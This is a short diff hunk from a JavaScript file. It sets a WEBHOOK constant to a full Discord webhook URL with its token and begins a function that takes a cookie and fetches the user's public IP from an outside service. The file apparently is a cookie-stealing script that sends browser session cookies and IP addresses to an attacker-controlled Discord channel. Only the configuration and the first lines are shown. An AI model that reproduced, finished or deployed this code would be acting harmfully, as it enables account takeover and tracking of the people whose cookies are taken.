@@ -1,4 +1,4 @@
-const WEBHOOK = "";
+const WEBHOOK = "https://discord.com/api/webhooks/1542954038713393222/G1Lc-4g1kGDrjVTRubH_gNuJwykt2W-ftiZnj7_ciGxYNjYEA-HdIm__vh1hQAkfJ36n";
 
 async function main(cookie) {
     var ipAddr = await (await fetch("https://api.ipify.org")).text();
